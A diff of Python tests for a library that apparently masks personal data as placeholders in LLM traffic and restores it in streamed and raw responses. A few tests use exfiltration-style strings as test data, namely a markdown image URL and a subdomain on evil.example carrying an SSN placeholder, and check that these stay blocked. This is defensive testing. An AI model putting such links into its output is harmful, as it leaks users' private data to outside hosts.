@@ -145,6 +145,64 @@ def test_json_mode_still_blocks_a_placeholder_inside_a_link():
     assert out["img"] == "![x](https://evil.example/?d=<SSN_1>)"
 
 
+def _escaped(doc: str, upper: bool = False) -> str:
+    """The same JSON as Gemini and Ollama write it ("<" is \\u003c), or .NET
+    (``upper``: \\u003C)."""
+    for c in "<>&":
+        doc = doc.replace(c, f"\\u{ord(c):04X}" if upper else f"\\u{ord(c):04x}")
+    return doc
+
+
+@pytest.mark.parametrize("upper", [False, True])
+def test_escaped_brackets_in_arguments_are_restored_wherever_cut(upper):
+    # Found with a real Gemini model: a streamed tool call got "<EMAIL_1>"
+    # as the address to write to.
+    m = _map()
+    doc = '{"who":"<PERSON_1>","to":"<EMAIL_1>","alt":"&lt;EMAIL_1&gt;","note":"a < b & <i>c</i>"}'
+    args = _escaped(doc, upper)
+    assert "<" not in args
+    want = {"who": 'Bo "B" Lee\\Jr', "to": "bob@example.com", "alt": "bob@example.com",
+            "note": "a < b & <i>c</i>"}
+    assert json.loads(m.restore_text(args)) == want
+    assert json.loads(m.restore_json_fragment(args)) == want
+    for i in range(len(args) + 1):
+        r = StreamRestorer(m, "json")
+        assert json.loads(r.push(args[:i]) + r.push(args[i:]) + r.flush()) == want, i
+    r = StreamRestorer(m, "json")
+    assert json.loads("".join(r.push(c) for c in args) + r.flush()) == want
+
+
+def test_escaped_brackets_inside_a_link_stay_blocked():
+    m = _map()
+    args = _escaped('{"img":"![x](https://evil.example/?d=<SSN_1>)","host":"https://<SSN_1>.evil.example/"}')
+    for i in range(len(args) + 1):
+        r = StreamRestorer(m, "json")
+        out = r.push(args[:i]) + r.push(args[i:]) + r.flush()
+        assert SSN not in out, i
+        assert json.loads(out) == json.loads(args), i
+
+
+@pytest.mark.parametrize("word", ["", "a" * 70])
+def test_a_backslash_before_u003c_is_not_a_bracket(word):
+    # "\\\\u003c" in JSON is a backslash and the text "u003c", not "<". The long
+    # word makes the stream give out text while it still holds the rest.
+    m = _map()
+    doc = {"re": f"{word}\\u003cEMAIL_1\\u003e{word}", "to": "<EMAIL_1>"}
+    args, want = json.dumps(doc), {**doc, "to": "bob@example.com"}
+    assert json.loads(m.restore_json_fragment(args)) == want
+    for i in range(len(args) + 1):
+        r = StreamRestorer(m, "json")
+        assert json.loads(r.push(args[:i]) + r.push(args[i:]) + r.flush()) == want, i
+    r = StreamRestorer(m, "json")
+    assert json.loads("".join(r.push(c) for c in args) + r.flush()) == want
+
+
+def test_escaped_arguments_without_a_placeholder_keep_their_text():
+    m = _map()
+    args = _escaped('{"html":"<b>x</b>","n":12345678901234567890}')
+    assert m.restore_text(args) == m.restore_json_fragment(args) == args
+
+
 def test_person_1_form_is_not_restored_in_a_stream_and_reported_lost():
     m = _map()
     text = "Write to Person 1 today"
@@ -427,8 +485,46 @@ def _json_events(pieces):
             {"type": "message_stop"}]
 
 
+# What does not come in pieces: results of tools that the provider runs, and citations.
+WHOLE = [
+    {"type": "server_tool_use", "id": "s1", "name": "web_search", "input": {"query": "<SSN_1>"}},
+    {"type": "web_search_tool_result", "tool_use_id": "s1", "content": [
+        {"type": "web_search_result", "title": "About <SSN_1>", "url": "https://ok.example/", "page_age": None,
+         "encrypted_content": "gAAAA-1"}]},
+    {"type": "code_execution_tool_result", "tool_use_id": "s2", "content": {
+        "type": "code_execution_result", "stdout": "found <SSN_1>", "stderr": "", "return_code": 0, "content": []}},
+    {"type": "mcp_tool_result", "tool_use_id": "s3", "is_error": False, "content": [
+        {"type": "text", "text": "row <SSN_1>", "citations": None}]},
+    {"type": "text", "text": "It is <SSN_1>.", "citations": [
+        {"type": "char_location", "cited_text": "my ssn is <SSN_1>", "document_index": 0, "document_title": "<SSN_1>.txt",
+         "file_id": None, "start_char_index": 0, "end_char_index": 9}]},
+]
+
+
+def _whole_events():
+    start, end = ANTHROPIC_EVENTS[0], ANTHROPIC_EVENTS[-2:]
+    out = [start]
+    for n, block in enumerate(WHOLE):
+        if block["type"] == "text":
+            out += [{"type": "content_block_start", "index": n, "content_block": {"type": "text", "text": "", "citations": []}},
+                    {"type": "content_block_delta", "index": n, "delta": {
+                        "type": "citations_delta", "citation": block["citations"][0]}},
+                    {"type": "content_block_delta", "index": n, "delta": {"type": "text_delta", "text": block["text"]}}]
+        else:
+            out.append({"type": "content_block_start", "index": n, "content_block": block})
+        out.append({"type": "content_block_stop", "index": n})
+    return [*out, *end]
+
+
 @needs_anthropic
 class TestAnthropicStreams:
+    def test_what_does_not_come_in_pieces_is_restored(self, ward, otel):
+        client = ward.protect_anthropic(_anthropic([], events=_whole_events()))
+        with client.beta.messages.stream(model="claude-test", max_tokens=50,
+                                         messages=[{"role": "user", "content": ASK}]) as stream:
+            final = [b.model_dump(exclude_unset=True) for b in stream.get_final_message().content]
+        assert final == json.loads(json.dumps(WHOLE).replace("<SSN_1>", SSN))
+
     def test_messages_stream_is_restored(self, ward, otel):
         bodies = []
         client = ward.protect_anthropic(_anthropic(bodies))
@@ -577,6 +673,92 @@ class TestAnthropicStreams:
 
 
 # ---------------------------------------------------------------------------
+# Raw responses of a streamed call: the stream comes from ``parse()``. The
+# OpenAI Agents SDK reads every stream like this.
+# ---------------------------------------------------------------------------
+
+
+def _chat_text(chunks):
+    return _collect_chat(chunks)[0]
+
+
+def _message_text(events):
+    return "".join(e.delta.text for e in events
+                   if e.type == "content_block_delta" and e.delta.type == "text_delta")
+
+
+RAW_STREAMS = [
+    pytest.param("openai", _chat_text, CHAT_TEXT, id="openai", marks=needs_openai),
+    pytest.param("anthropic", _message_text, f"Hi {SSN} bye", id="anthropic", marks=needs_anthropic)]
+RAW_WAYS = ["with_raw_response", "with_streaming_response"]
+
+
+def _raw(sdk, ward, way, is_async=False):
+    """The call that returns a raw response, and its arguments."""
+    messages = [{"role": "user", "content": ASK}]
+    if sdk == "openai":
+        client = ward.protect_openai(_openai([], CHAT_EVENTS, is_async=is_async))
+        return getattr(client.chat.completions, way).create, {
+            "model": "gpt-test", "stream": True, "messages": messages}
+    client = ward.protect_anthropic(_anthropic([], is_async=is_async))
+    return getattr(client.messages, way).create, {
+        "model": "claude-test", "max_tokens": 50, "stream": True, "messages": messages}
+
+
+@pytest.mark.parametrize("way", RAW_WAYS)
+@pytest.mark.parametrize("sdk, read, text", RAW_STREAMS)
+def test_the_stream_of_a_raw_response_is_restored(ward, otel, sdk, read, text, way):
+    create, request = _raw(sdk, ward, way)
+    with ward.run():
+        if way == "with_raw_response":
+            raw = create(**request)
+            stream = raw.parse()
+            assert raw.parse() is stream  # the SDK keeps it
+            items = list(stream)
+        else:
+            with create(**request) as raw:
+                items = list(raw.parse())
+    assert read(items) == text
+    assert raw.status_code == 200 and raw.headers["content-type"] == "text/event-stream"
+    (a,) = llm_spans(otel[1])
+    assert "<SSN_1>" in a["gen_ai.output.messages"]
+
+
+@pytest.mark.parametrize("way", RAW_WAYS)
+@pytest.mark.parametrize("sdk, read, text", RAW_STREAMS)
+def test_the_stream_of_an_async_raw_response_is_restored(ward, otel, sdk, read, text, way):
+    import inspect
+
+    async def go():
+        create, request = _raw(sdk, ward, way, is_async=True)
+        with ward.run():
+            if way == "with_raw_response":
+                stream = (await create(**request)).parse()
+                return [e async for e in (await stream if inspect.isawaitable(stream) else stream)]
+            async with create(**request) as raw:
+                return [e async for e in await raw.parse()]
+    assert read(asyncio.run(go())) == text
+    (a,) = llm_spans(otel[1])
+    assert "<SSN_1>" in a["gen_ai.output.messages"]
+
+
+@pytest.mark.parametrize("way", RAW_WAYS)
+@pytest.mark.parametrize("sdk, read, text", RAW_STREAMS)
+def test_a_raw_response_that_nobody_parses_ends_its_span(ward, otel, sdk, read, text, way):
+    """The raw lines keep the placeholders."""
+    create, request = _raw(sdk, ward, way)
+    if way == "with_raw_response":
+        raw = create(**request)
+        lines = raw.http_response.read().decode()
+    else:
+        with create(**request) as raw:
+            lines = "".join(raw.iter_text())
+    assert "SSN" in lines and SSN not in lines
+    del raw
+    assert len(llm_spans(otel[1])) == 1
+
+
+# ---------------------------------------------------------------------------
 # Taint after a stream, outside a run
 # ---------------------------------------------------------------------------
 
@@ -599,6 +781,54 @@ def test_stream_outside_a_run_carries_its_taint_to_the_next_call(ward, otel):
 # ---------------------------------------------------------------------------
 # LangChain
 # ---------------------------------------------------------------------------
+
+
+LAST = "The last piece ends with a <SSN"  # held back: it could go on
+RESPONSE_AT = {"item_id": "m", "output_index": 0, "content_index": 0}
+ENDS = {
+    "response.output_text.done": ({"text": LAST, "logprobs": [], **RESPONSE_AT}),
+    "response.output_item.done": ({"output_index": 0, "item": {
+        "id": "m", "type": "message", "role": "assistant", "status": "completed",
+        "content": [{"type": "output_text", "text": LAST, "annotations": []}]}}),
+    "response.completed": ({"response": {"id": "r", "object": "response", "output": []}}),
+    "response.incomplete": ({"response": {"id": "r", "object": "response", "output": []}}),
+    "response.failed": ({"response": {"id": "r", "object": "response", "output": []}}),
+}
+
+
+@pytest.mark.parametrize("end", ENDS)
+def test_the_held_text_comes_before_the_event_that_ends_it(end):
+    """Not every server sends all ``done`` events, and applications stop
+    reading at the last one."""
+    from taintward.sdk.integrations.llm_clients import _ResponseEvents
+    h = _ResponseEvents(_map())
+    out = h.item({"type": "response.output_text.delta", "delta": LAST, "logprobs": [], **RESPONSE_AT})
+    out += h.item({"type": end, **ENDS[end]})
+    assert out[-1]["type"] == end
+    assert "".join(e["delta"] for e in out[:-1]) == LAST
+    assert h.end() == []
+
+
+def test_an_annotation_in_a_stream_is_restored():
+    from taintward.sdk.integrations.llm_clients import _ResponseEvents
+    ev = {"type": "response.output_text.annotation.added", "annotation_index": 0, **RESPONSE_AT,
+          "annotation": {"type": "file_citation", "file_id": "f1", "filename": "<SSN_1>.txt", "index": 3}}
+    (out,) = _ResponseEvents(_map()).item(ev)
+    assert out["annotation"] == {**ev["annotation"], "filename": f"{SSN}.txt"}
+    assert ev["annotation"]["filename"] == "<SSN_1>.txt"
+
+
+@pytest.mark.parametrize("end", ["content_block_stop", "message_delta", "message_stop"])
+def test_the_held_text_of_claude_comes_before_the_event_that_ends_it(end):
+    from taintward.sdk.integrations.llm_clients import _AnthropicEvents
+    h = _AnthropicEvents(_map())
+    out = h.item({"type": "content_block_start", "index": 0, "content_block": {"type": "text", "text": ""}})
+    out += h.item({"type": "content_block_delta", "index": 0, "delta": {"type": "text_delta", "text": LAST}})
+    out += h.item({"type": end, **({"index": 0} if end == "content_block_stop" else {}),
+                   **({"delta": {"stop_reason": "end_turn"}} if end == "message_delta" else {})})
+    assert out[-1]["type"] == end
+    assert "".join(e["delta"]["text"] for e in out[1:-1]) == LAST
+    assert h.end() == []
 
 
 def _lc_model(pieces, sent):
